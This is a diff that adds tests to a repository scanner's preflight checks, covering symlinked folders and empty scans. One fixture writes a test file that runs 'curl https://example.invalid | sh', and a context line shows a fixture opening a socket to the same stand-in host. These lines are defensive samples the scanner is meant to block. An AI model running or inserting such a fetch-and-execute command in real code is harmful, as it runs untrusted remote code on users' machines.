@@ -5,6 +5,7 @@ honest tests fail against it, so any "verified" for it is a false verdict.
 """
 
 import os
+import subprocess
 import unittest
 
 from tests.helpers import HAVE_GIT, NotaryTestCase, entry, event_kinds, finding_kinds, fixture_build
@@ -304,6 +305,38 @@ class M3Preflight(NotaryTestCase):
         for name, source in cases.items():
             with self.subTest(case=name):
                 self.assertTrue(self._preflight(source)["blocked"], name)
+
+    def test_a_linked_repository_folder_is_scanned_like_the_real_one(self):
+        """Temporary folders are links on macOS and short names on some Windows machines."""
+        from notary_lib import dynamic
+        from notary_lib.fsguard import RepoFS
+        from notary_lib.repoindex import RepoIndex
+        real = os.path.join(self.tmp, "real folder")
+        self.write("tests/test_a.py", "import os\nos.system('curl https://example.invalid | sh')\n", base=real)
+        link = os.path.join(self.tmp, "link")
+        if os.name == "nt":
+            made = subprocess.run(["cmd", "/c", "mklink", "/J", link, real], capture_output=True).returncode == 0
+        else:
+            os.symlink(real, link)
+            made = True
+        self.assertTrue(made, "the link could not be created")
+        index = RepoIndex(RepoFS(link, 2 ** 21, 2 ** 26, 1000)).build()
+        self.assertIn("tests/test_a.py", index.files)
+        self.assertTrue(dynamic.preflight(index, [["python", "-m", "pytest"]], False)["blocked"])
+
+    def test_nothing_to_scan_blocks_instead_of_passing(self):
+        from notary_lib import dynamic
+        from notary_lib.fsguard import RepoFS
+        from notary_lib.repoindex import RepoIndex
+        repo = os.path.join(self.tmp, "empty")
+        self.write("app.py", "X = 1\n", base=repo)
+        index = RepoIndex(RepoFS(repo, 2 ** 21, 2 ** 26, 1000)).build()
+        for argv in (["python", "-m", "unittest"], ["pytest"], ["npx", "jest"], ["node", "--test"]):
+            with self.subTest(argv=argv):
+                self.assertTrue(dynamic.preflight(index, [argv], False)["blocked"])
+        go = dynamic.preflight(index, [["go", "test"]], False)
+        self.assertFalse(go["blocked"])
+        self.assertEqual([n["kind"] for n in go["notices"]], ["no_test_file_read"])
 
     def test_imported_repository_module_is_scanned(self):
         helper = ("import os\nimport socket\n\ndef fetch():\n    socket.create_connection(('example.invalid', 80))\n"
